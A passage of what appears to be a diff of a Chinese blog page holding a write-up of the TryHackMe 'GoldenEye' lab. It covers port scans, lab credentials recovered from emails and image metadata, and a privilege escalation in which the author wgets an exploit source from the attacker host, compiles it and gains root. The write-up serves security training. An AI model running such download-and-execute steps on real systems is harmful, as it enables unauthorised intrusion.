aria-label="打开检索面板"><span>⌘K</span> <span class="hidden text-[11.5px] font-normal text-ink-2 sm:inline">检索</span></button> <button type="button" class="ia-key" aria-label="切换到深色纸面">深色</button></div></div></div><!----> <!--[-1--><!--]--><!----><!--]--><!--]--> <!--[-1--><!--]--><!--]-->
+<h2 id="webshell"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#webshell"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>webshell</h2>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>$ id</span></span>
+<span class="line"><span>id</span></span>
+<span class="line"><span>uid=33(www-data) gid=33(www-data) groups=33(www-data)</span></span>
+<span class="line"><span>$</span></span>
+<span class="line"><span></span></span></code></pre>
+<h2 id="usershell"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#usershell"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>usershell</h2>
+<h2 id="rootshell"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#rootshell"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>rootshell</h2>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>www-data@ubuntu:/tmp$ wget 10.17.5.121:8888/cc.c</span></span>
+<span class="line"><span>--2024-11-18 06:13:27--  http://10.17.5.121:8888/cc.c</span></span>
+<span class="line"><span>Connecting to 10.17.5.121:8888... connected.</span></span>
+<span class="line"><span>HTTP request sent, awaiting response... 200 OK</span></span>
+<span class="line"><span>Length: 5120 (5.0K) [text/x-csrc]</span></span>
+<span class="line"><span>Saving to: 'cc.c'</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>100%[==========================================================================>] 5,120       --.-K/s   in 0s</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>2024-11-18 06:13:27 (29.3 MB/s) - 'cc.c' saved [5120/5120]</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>www-data@ubuntu:/tmp$ cc cc.c -o c</span></span>
+<span class="line"><span>cc.c:94:1: warning: control may reach end of non-void function [-Wreturn-type]</span></span>
+<span class="line"><span>}</span></span>
+<span class="line"><span>^</span></span>
+<span class="line"><span>cc.c:106:12: warning: implicit declaration of function 'unshare' is invalid in C99 [-Wimplicit-function-declaration]</span></span>
+<span class="line"><span>        if(unshare(CLONE_NEWUSER) != 0)</span></span>
+<span class="line"><span>           ^</span></span>
+<span class="line"><span>cc.c:111:17: warning: implicit declaration of function 'clone' is invalid in C99 [-Wimplicit-function-declaration]</span></span>
+<span class="line"><span>                clone(child_exec, child_stack + (1024*1024), clone_flags, NULL);</span></span>
+<span class="line"><span>                ^</span></span>
+<span class="line"><span>cc.c:117:13: warning: implicit declaration of function 'waitpid' is invalid in C99 [-Wimplicit-function-declaration]</span></span>
+<span class="line"><span>            waitpid(pid, &#x26;status, 0);</span></span>
+<span class="line"><span>            ^</span></span>
+<span class="line"><span>cc.c:127:5: warning: implicit declaration of function 'wait' is invalid in C99 [-Wimplicit-function-declaration]</span></span>
+<span class="line"><span>    wait(NULL);</span></span>
+<span class="line"><span>    ^</span></span>
+<span class="line"><span>5 warnings generated.</span></span>
+<span class="line"><span>www-data@ubuntu:/tmp$ ./c</span></span>
+<span class="line"><span>spawning threads</span></span>
+<span class="line"><span>mount #1</span></span>
+<span class="line"><span>mount #2</span></span>
+<span class="line"><span>child threads done</span></span>
+<span class="line"><span>/etc/ld.so.preload created</span></span>
+<span class="line"><span>creating shared library</span></span></code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>child threads done</span></span>
+<span class="line"><span>/etc/ld.so.preload created</span></span>
+<span class="line"><span>creating shared library</span></span>
+<span class="line"><span># id</span></span>
+<span class="line"><span>uid=0(root) gid=0(root) groups=0(root),33(www-data)</span></span>
+<span class="line"><span># find / -name *flag* 2>/dev/null</span></span></code></pre>
+<h2 id="知识点回顾"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#知识点回顾"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>知识点回顾</h2>
+<h2 id="总结"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#总结"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>总结</h2><!----></article> <!--[0--><div class="font-ui mt-14 flex flex-wrap items-center gap-x-4 gap-y-1.5 text-[12.5px] text-ink-2"><!--[--><a href="/tags/%E9%9D%B6%E5%9C%BA/" class="-my-1 py-1 transition-colors hover:text-ink"><span class="font-mono text-fade">#</span>靶场</a><a href="/tags/thm/" class="-my-1 py-1 transition-colors hover:text-ink"><span class="font-mono text-fade">#</span>THM</a><!--]--></div><!--]--> <nav aria-label="上下篇" class="mt-14 grid gap-7 pt-2 sm:grid-cols-2"><!--[0--><a href="/posts/2024/%E6%9C%AA%E6%8E%88%E6%9D%83%E7%94%A8%E6%88%B7%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/" class="group space-y-1.5"><div class="font-ui text-[12px] text-ink-2">‹ 上一篇</div> <p class="text-[14.5px] leading-[1.5] text-ink transition-opacity group-hover:opacity-70">未授权用户文件上传漏洞</p></a><!--]--> <!--[0--><a href="/posts/2024/lantern/" class="group space-y-1.5 text-left sm:text-right"><div class="font-ui text-[12px] text-ink-2">下一篇 ›</div> <p class="text-[14.5px] leading-[1.5] text-ink transition-opacity group-hover:opacity-70">lantern</p></a><!--]--></nav> <!----><!--[-1--><!--]--><!----> <!--[0--><aside aria-label="目录" class="font-ui fixed top-24 right-8 hidden w-52 opacity-80 transition-opacity duration-160 focus-within:opacity-100 hover:opacity-100 xl:block"><div class="ia-scroll-mask max-h-[calc(100vh-10rem)] overflow-y-auto pr-1 pb-5"><ul class="space-y-1.5 text-[12px] leading-[1.45]"><!--[--><li class="relative pl-3"><!--[-1--><!--]--> <a href="#题目描述" data-toc-id="题目描述" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">题目描述</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#基本信息" data-toc-id="基本信息" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">基本信息</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#信息搜集" data-toc-id="信息搜集" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">信息搜集</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#端口扫描" data-toc-id="端口扫描" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">端口扫描</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#路径枚举" data-toc-id="路径枚举" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">路径枚举</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#漏洞发现" data-toc-id="漏洞发现" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞发现</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#pop命令" data-toc-id="pop命令" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">pop命令</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#漏洞利用" data-toc-id="漏洞利用" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞利用</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#webshell" data-toc-id="webshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">webshell</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#usershell" data-toc-id="usershell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">usershell</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#rootshell" data-toc-id="rootshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">rootshell</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#知识点回顾" data-toc-id="知识点回顾" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">知识点回顾</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#总结" data-toc-id="总结" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">总结</a></li><!--]--></ul></div></aside><!--]--> <!--[-1--><!--]--><!----><!----></div><!--]--><!----></main> <footer class="mt-24 pb-[calc(5rem+env(safe-area-inset-bottom))]"><div class="ia-sheet"><div class="font-ui flex flex-wrap items-center justify-between gap-3 text-[12px] leading-[1.5] text-ink-2"><div class="flex flex-wrap items-center gap-x-3 gap-y-1"><a href="https://github.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">GitHub</a> <span class="text-fade">·</span> <a href="https://x.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">X</a> <span class="text-fade">·</span> <a href="mailto:0xfelixli@gmail.com" class="py-1 transition-colors hover:text-ink">Email</a> <span class="text-fade">·</span> <a href="/rss.xml" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">RSS</a> <span class="text-fade">·</span> <a href="/llms.txt" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">llms.txt</a></div> <span class="ia-meta text-[11px] text-ink-2">© 2026 Felix Leo</span></div></div></footer> <div class="fixed right-0 bottom-0 left-0 z-30 border-t border-hairline bg-bar pb-[env(safe-area-inset-bottom)]"><div class="relative mx-auto flex h-11 w-full max-w-[728px] items-center justify-between gap-2.5 px-4 sm:pl-14 sm:pr-8"><div class="ia-meta min-w-0 truncate text-[11.5px] leading-[1.45] text-ink-2"><!--[-1--><span>Felix Leo</span><!--]--></div> <div class="flex shrink-0 items-center gap-1.5 sm:gap-2"><!--[-1--><!--]--> <button type="button" aria-expanded="false" aria-haspopup="dialog" aria-label="排版设置" title="排版字体与行距" class="ia-key">Aa</button> <button type="button" class="ia-key" aria-label="打开检索面板"><span class="tracking-[0.04em]">⌘K</span> <span class="font-ui hidden text-[11.5px] font-normal text-ink-2 sm:inline">检索</span></button> <button type="button" class="ia-key" aria-label="切换到深色纸面">深色</button></div> <!--[-1--><!--]--></div></div><!----> <!--[-1--><!--]--><!----><!--]--><!--]--> <!--[-1--><!--]--><!--]-->
 			
 			<script>
 				{
-					__sveltekit_14lltww = {
+					__sveltekit_1ni2dg4 = {
 						base: new URL("../../..", location).pathname.slice(0, -1)
 					};
 
 					const element = document.currentScript.parentElement;
 
 					Promise.all([
-						import("../../../_app/immutable/entry/start.Ct6W1PO4.js"),
-						import("../../../_app/immutable/entry/app.dE6dEsAX.js")
+						import("../../../_app/immutable/entry/start.CgqzXziJ.js"),
+						import("../../../_app/immutable/entry/app.7Oq0N-NS.js")
 					]).then(([kit, app]) => {
 						kit.start(app, element, {
 							node_ids: [0, 8],
-							data: [null,{type:"data",data:{post:{id:"2024/goldeneye",year:"2024",slug:"goldeneye",segments:["2024","goldeneye"],url:"/posts/2024/goldeneye/",title:"GoldenEye",description:"GoldenEye 靶场记录，整理信息泄露、邮箱服务枚举、Web 入口发现和提权过程。",author:"felix",pubDatetime:"2024-11-17T16:00:00.000Z",modDatetime:null,tags:["靶场","THM"],featured:false,draft:false,category:"lab",readingMinutes:1,wordCount:94,coverImage:"/assets/img/Pasted%20image%2020241118205552.png",canonicalURL:void 0},html:"\u003Ch2 id=\"题目描述\">题目描述\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#题目描述\">#\u003C/a>\u003C/h2>\n\u003Cblockquote>\n\u003Cp>难度：\n描述：\n前置条件：\u003C/p>\n\u003C/blockquote>\n\u003Chr>\n\u003Ch2 id=\"基本信息\">基本信息\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#基本信息\">#\u003C/a>\u003C/h2>\n\u003Ctable class=\"article-table\">\n\u003Cthead>\n\u003Ctr>\n\u003Cth>🚀\u003C/th>\n\u003Cth>本地机器信息\u003C/th>\n\u003Cth>目标机器信息\u003C/th>\n\u003C/tr>\n\u003C/thead>\n\u003Ctbody>\n\u003Ctr>\n\u003Ctd>IP\u003C/td>\n\u003Ctd>10.17.5.121\u003C/td>\n\u003Ctd>10.10.112.90\u003C/td>\n\u003C/tr>\n\u003Ctr>\n\u003Ctd>OS\u003C/td>\n\u003Ctd>kali\u003C/td>\n\u003Ctd>Linxu\u003C/td>\n\u003C/tr>\n\u003C/tbody>\n\u003C/table>\n\u003Ch2 id=\"信息搜集\">信息搜集\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#信息搜集\">#\u003C/a>\u003C/h2>\n\u003Ch3 id=\"端口扫描\">端口扫描\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#端口扫描\">#\u003C/a>\u003C/h3>\n\u003Cp>端口信息\u003C/p>\n\u003Cpre>\u003Ccode>PORT      STATE SERVICE REASON\n25/tcp    open  smtp    syn-ack\n80/tcp    open  http    syn-ack\n55006/tcp open  unknown syn-ack\n55007/tcp open  unknown syn-ack\n\nRead data files from: /usr/bin/../share/nmap\nNmap done: 1 IP address (1 host up) scanned in 0.68 seconds\n\n|_  Supported Methods: POST OPTIONS GET HEAD\n|_http-server-header: Apache/2.4.7 (Ubuntu)\n|_http-title: GoldenEye Primary Admin Server\n55006/tcp open  ssl/pop3 syn-ack Dovecot pop3d\n|_pop3-capabilities: CAPA TOP SASL(PLAIN) AUTH-RESP-CODE USER RESP-CODES UIDL PIPELINING\n| ssl-cert: Subject: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost\n| Issuer: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost\n| Public Key type: rsa\n| Public Key bits: 2048\n| Signature Algorithm: sha256WithRSAEncryption\n| Not valid before: 2018-04-24T03:23:52\n| Not valid after:  2028-04-23T03:23:52\n| MD5:   d039 2e71 c76a 2cb3 e694 ec40 7228 ec63\n| SHA-1: 9d6a 92eb 5f9f e9ba 6cbd dc93 55fa 5754 219b 0b77\n| -----BEGIN CERTIFICATE-----\n| MIIDnTCCAoWgAwIBAgIJAOZHv9ZnCiJ+MA0GCSqGSIb3DQEBCwUAMGUxHDAaBgNV\n| BAoME0RvdmVjb3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAG\n| A1UEAwwJbG9jYWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDAe\n| Fw0xODA0MjQwMzIzNTJaFw0yODA0MjMwMzIzNTJaMGUxHDAaBgNVBAoME0RvdmVj\n| b3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAGA1UEAwwJbG9j\n| YWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDCCASIwDQYJKoZI\n| hvcNAQEBBQADggEPADCCAQoCggEBAMo64gzxBeOvt+rgUQncWU2OJESGR5YJ9Mcd\n| h0nF6m0o+zXwvkSx+SW5I3I/mpJugQfsc2lW4txo3xoAbvVgc2kpkkna8ojodTS3\n| iUyKXwN3y2KG/jyBcrH+rZcs5FIpt5tDB/F1Uj0cdAUZ+J/v2NEw1w+KjlX2D0Zr\n| xpgnJszmEMJ3DxNBc8+JiROMT7V8iYu9/Cd8ulAdS8lSPFE+M9/gZBsRbzRWD3D/\n| OtDaPzBTlb6es4NfrfPBanD7zc8hwNL5AypUG/dUhn3k3rjUNplIlVD1lSesI+wM\n| 9bIIVo3IFQEqiNnTdFVz4+EOr8hI7SBzsXTOrxtH23NQ6MrGbLUCAwEAAaNQME4w\n| HQYDVR0OBBYEFFGO3VTitI69jNHsQzOz/7wwmdfaMB8GA1UdIwQYMBaAFFGO3VTi\n| tI69jNHsQzOz/7wwmdfaMAwGA1UdEwQFMAMBAf8wDQYJKoZIhvcNAQELBQADggEB\n| AMm4cTA4oSLGXG+wwiJWD/2UjXta7XAAzXofrDfkRmjyPhMTsuwzfUbU+hHsVjCi\n| CsjV6LkVxedX4+EQZ+wSa6lXdn/0xlNOk5VpMjYkvff0ODTGTmRrKgZV3L7K/p45\n| FI1/vD6ziNUlaTzKFPkmW59oGkdXfdJ06Y7uo7WQALn2FI2ZKecDSK0LonWnA61a\n| +gXFctOYRnyMtwiaU2+U49O8/vSDzcyF0wD5ltydCAqCdMTeeo+9DNa2u2IOZ4so\n| yPyR+bfnTC45hue/yiyOfzDkBeCGBqXFYcox+EUm0CPESYYNk1siFjjDVUNjPGmm\n| e1/vPH7tRtldZFSfflyHUsA=\n|_-----END CERTIFICATE-----\n|_ssl-date: TLS randomness does not represent time\n55007/tcp open  pop3     syn-ack Dovecot pop3d\n|_pop3-capabilities: CAPA AUTH-RESP-CODE USER RESP-CODES TOP SASL(PLAIN) STLS PIPELINING UIDL\n| ssl-cert: Subject: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost\n| Issuer: commonName=localhost/organizationName=Dovecot mail server/organizationalUnitName=localhost/emailAddress=root@localhost\n| Public Key type: rsa\n| Public Key bits: 2048\n| Signature Algorithm: sha256WithRSAEncryption\n| Not valid before: 2018-04-24T03:23:52\n| Not valid after:  2028-04-23T03:23:52\n| MD5:   d039 2e71 c76a 2cb3 e694 ec40 7228 ec63\n| SHA-1: 9d6a 92eb 5f9f e9ba 6cbd dc93 55fa 5754 219b 0b77\n| -----BEGIN CERTIFICATE-----\n| MIIDnTCCAoWgAwIBAgIJAOZHv9ZnCiJ+MA0GCSqGSIb3DQEBCwUAMGUxHDAaBgNV\n| BAoME0RvdmVjb3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAG\n| A1UEAwwJbG9jYWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDAe\n| Fw0xODA0MjQwMzIzNTJaFw0yODA0MjMwMzIzNTJaMGUxHDAaBgNVBAoME0RvdmVj\n| b3QgbWFpbCBzZXJ2ZXIxEjAQBgNVBAsMCWxvY2FsaG9zdDESMBAGA1UEAwwJbG9j\n| YWxob3N0MR0wGwYJKoZIhvcNAQkBFg5yb290QGxvY2FsaG9zdDCCASIwDQYJKoZI\n| hvcNAQEBBQADggEPADCCAQoCggEBAMo64gzxBeOvt+rgUQncWU2OJESGR5YJ9Mcd\n| h0nF6m0o+zXwvkSx+SW5I3I/mpJugQfsc2lW4txo3xoAbvVgc2kpkkna8ojodTS3\n| iUyKXwN3y2KG/jyBcrH+rZcs5FIpt5tDB/F1Uj0cdAUZ+J/v2NEw1w+KjlX2D0Zr\n| xpgnJszmEMJ3DxNBc8+JiROMT7V8iYu9/Cd8ulAdS8lSPFE+M9/gZBsRbzRWD3D/\n| OtDaPzBTlb6es4NfrfPBanD7zc8hwNL5AypUG/dUhn3k3rjUNplIlVD1lSesI+wM\n| 9bIIVo3IFQEqiNnTdFVz4+EOr8hI7SBzsXTOrxtH23NQ6MrGbLUCAwEAAaNQME4w\n| HQYDVR0OBBYEFFGO3VTitI69jNHsQzOz/7wwmdfaMB8GA1UdIwQYMBaAFFGO3VTi\n| tI69jNHsQzOz/7wwmdfaMAwGA1UdEwQFMAMBAf8wDQYJKoZIhvcNAQELBQADggEB\n| AMm4cTA4oSLGXG+wwiJWD/2UjXta7XAAzXofrDfkRmjyPhMTsuwzfUbU+hHsVjCi\n| CsjV6LkVxedX4+EQZ+wSa6lXdn/0xlNOk5VpMjYkvff0ODTGTmRrKgZV3L7K/p45\n| FI1/vD6ziNUlaTzKFPkmW59oGkdXfdJ06Y7uo7WQALn2FI2ZKecDSK0LonWnA61a\n| +gXFctOYRnyMtwiaU2+U49O8/vSDzcyF0wD5ltydCAqCdMTeeo+9DNa2u2IOZ4so\n| yPyR+bfnTC45hue/yiyOfzDkBeCGBqXFYcox+EUm0CPESYYNk1siFjjDVUNjPGmm\n| e1/vPH7tRtldZFSfflyHUsA=\n|_-----END CERTIFICATE-----\n|_ssl-date: TLS randomness does not represent time\n\nNSE: Script Post-scanning.\nNSE: Starting runlevel 1 (of 3) scan.\nInitiating NSE at 20:38\nCompleted NSE at 20:38, 0.00s elapsed\nNSE: Starting runlevel 2 (of 3) scan.\nInitiating NSE at 20:38\nCompleted NSE at 20:38, 0.00s elapsed\nNSE: Starting runlevel 3 (of 3) scan.\nInitiating NSE at 20:38\nCompleted NSE at 20:38, 0.00s elapsed\nRead data files from: /usr/bin/../share/nmap\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\nNmap done: 1 IP address (1 host up) scanned in 42.11 seconds\n\n\u003C/code>\u003C/pre>\n\u003Ch3 id=\"路径枚举\">路径枚举\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#路径枚举\">#\u003C/a>\u003C/h3>\n\u003Cp>信息泄露\n\u003Ccode>Boris\u003C/code>\u003C/p>\n\u003Cpre>\u003Ccode>`&#x26;#73;&#x26;#110;&#x26;#118;&#x26;#105;&#x26;#110;&#x26;#99;&#x26;#105;&#x26;#98;&#x26;#108;&#x26;#101;&#x26;#72;&#x26;#97;&#x26;#99;&#x26;#107;&#x26;#51;&#x26;#114;` 是 **HTML 实体编码**（HTML Character Entities），其中每个 `&#x26;#x;` 表示一个字符的 Unicode 编码。具体来说，这些数字是字符的 Unicode 代码点（十进制表示）。\n\n让我们将每个数字转换为对应的字符：\n\n1. `&#x26;#73;` = **I**\n2. `&#x26;#110;` = **n**\n3. `&#x26;#118;` = **v**\n4. `&#x26;#105;` = **i**\n5. `&#x26;#110;` = **n**\n6. `&#x26;#99;` = **c**\n7. `&#x26;#105;` = **i**\n8. `&#x26;#98;` = **b**\n9. `&#x26;#108;` = **l**\n10. `&#x26;#101;` = **e**\n11. `&#x26;#72;` = **H**\n12. `&#x26;#97;` = **a**\n13. `&#x26;#99;` = **c**\n14. `&#x26;#107;` = **k**\n15. `&#x26;#51;` = **3**\n16. `&#x26;#114;` = **r**\n\n将这些字符拼接起来，得到的字符串是：\n\n**\"InvincibleHack3r\"**\n\n因此，`&#x26;#73;&#x26;#110;&#x26;#118;&#x26;#105;&#x26;#110;&#x26;#99;&#x26;#105;&#x26;#98;&#x26;#108;&#x26;#101;&#x26;#72;&#x26;#97;&#x26;#99;&#x26;#107;&#x26;#51;&#x26;#114;` 是 **\"InvincibleHack3r\"** 的 HTML 实体编码。\n\n这是一种通过使用数字编码（Unicode 代码点）来表示文本字符的方式，通常用于防止 HTML 中的特殊字符被浏览器错误解析或显示。\n\u003C/code>\u003C/pre>\n\u003Ch2 id=\"漏洞发现\">漏洞发现\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#漏洞发现\">#\u003C/a>\u003C/h2>\n\u003Cp>凭证\u003C/p>\n\u003Cpre>\u003Ccode>boris\nInvincibleHack3r\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>端口 55007\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>Qualified GoldenEye Network Operator Supervisors: \nNatalya\nBoris\n\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118205552.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\nsecret1!\u003C/p>\n\u003Ch2 id=\"pop命令\">pop命令\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#pop命令\">#\u003C/a>\u003C/h2>\n\u003Cpre>\u003Ccode>nc pop.example.com 110\n# Server: +OK POP3 server ready\nUSER test@example.com\n# Server: +OK User accepted\nPASS mysecretpassword\n# Server: +OK Mailbox locked and ready\nSTAT\n# Server: +OK 2 3200\nLIST\n# Server: +OK 2 messages:\n# Server: 1 1600\n# Server: 2 1600\nRETR 1\n# Server: (邮件内容)\nQUIT\n# Server: +OK Goodbye\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>Return-Path: &#x3C;root@ubuntu>\nX-Original-To: natalya\nDelivered-To: natalya@ubuntu\nReceived: from ok (localhost [127.0.0.1])\n        by ubuntu (Postfix) with ESMTP id D5EDA454B1\n        for &#x3C;natalya>; Tue, 10 Apr 1995 19:45:33 -0700 (PDT)\nMessage-Id: &#x3C;20180425024542.D5EDA454B1@ubuntu>\nDate: Tue, 10 Apr 1995 19:45:33 -0700 (PDT)\nFrom: root@ubuntu\n\nNatalya, please you need to stop breaking boris' codes. Also, you are GNO supervisor for training. I will email you once a student is designated to you.\n\nAlso, be cautious of possible network breaches. We have intel that GoldenEye is being sought after by a crime syndicate named Janus.\n.\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>Return-Path: &#x3C;root@ubuntu>\nX-Original-To: natalya\nDelivered-To: natalya@ubuntu\nReceived: from root (localhost [127.0.0.1])\n        by ubuntu (Postfix) with SMTP id 17C96454B1\n        for &#x3C;natalya>; Tue, 29 Apr 1995 20:19:42 -0700 (PDT)\nMessage-Id: &#x3C;20180425031956.17C96454B1@ubuntu>\nDate: Tue, 29 Apr 1995 20:19:42 -0700 (PDT)\nFrom: root@ubuntu\n\nOk Natalyn I have a new student for you. As this is a new system please let me or boris know if you see any config issues, especially is it's related to security...even if it's not, just enter it in under the guise of \"security\"...it'll get the change order escalated without much hassle :)\n\nOk, user creds are:\n\nusername: xenia\npassword: RCP90rulez!\n\nBoris verified her as a valid contractor so just create the account ok?\n\nAnd if you didn't have the URL on outr internal Domain: severnaya-station.com/gnocertdir\n**Make sure to edit your host file since you usually work remote off-network....\n\nSince you're a Linux user just point this servers IP to severnaya-station.com in /etc/hosts.\n\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118211658.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cpre>\u003Ccode>username: xenia\npassword: RCP90rulez!\n\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118212131.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>hyrda pop3\u003C/p>\n\u003Cp>doak\ngoat\u003C/p>\n\u003Cp>email\nUsername — dr_doak &#x26; Password — 4England!\u003C/p>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118212629.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cpre>\u003Ccode>└─$ exiftool for-007.jpg\nExifTool Version Number         : 13.00\nFile Name                       : for-007.jpg\nDirectory                       : .\nFile Size                       : 15 kB\nFile Modification Date/Time     : 2018:04:25 08:40:02+08:00\nFile Access Date/Time           : 2024:11:18 21:27:37+08:00\nFile Inode Change Date/Time     : 2024:11:18 21:27:37+08:00\nFile Permissions                : -rw-r--r--\nFile Type                       : JPEG\nFile Type Extension             : jpg\nMIME Type                       : image/jpeg\nJFIF Version                    : 1.01\nX Resolution                    : 300\nY Resolution                    : 300\nExif Byte Order                 : Big-endian (Motorola, MM)\nImage Description               : eFdpbnRlcjE5OTV4IQ==\nMake                            : GoldenEye\nResolution Unit                 : inches\nSoftware                        : linux\nArtist                          : For James\nY Cb Cr Positioning             : Centered\nExif Version                    : 0231\nComponents Configuration        : Y, Cb, Cr, -\nUser Comment                    : For 007\nFlashpix Version                : 0100\nImage Width                     : 313\nImage Height                    : 212\nEncoding Process                : Baseline DCT, Huffman coding\nBits Per Sample                 : 8\nColor Components                : 3\nY Cb Cr Sub Sampling            : YCbCr4:4:4 (1 1)\nImage Size                      : 313x212\nMegapixels                      : 0.066\n\u003C/code>\u003C/pre>\n\u003Cpre>\u003Ccode>┌──(kali㉿LeoBook)-[~/seclab]\n└─$ echo \"eFdpbnRlcjE5OTV4IQ==\"|base64 -d\nxWinter1995x!\n\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118213042.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118213448.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Ch2 id=\"漏洞利用\">漏洞利用\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#漏洞利用\">#\u003C/a>\u003C/h2>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118215501.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118215517.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Ch2 id=\"webshell\">webshell\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#webshell\">#\u003C/a>\u003C/h2>\n\u003Cpre>\u003Ccode>$ id\nid\nuid=33(www-data) gid=33(www-data) groups=33(www-data)\n$\n\n\u003C/code>\u003C/pre>\n\u003Ch2 id=\"usershell\">usershell\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#usershell\">#\u003C/a>\u003C/h2>\n\u003Ch2 id=\"rootshell\">rootshell\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#rootshell\">#\u003C/a>\u003C/h2>\n\u003Cpre>\u003Ccode>www-data@ubuntu:/tmp$ wget 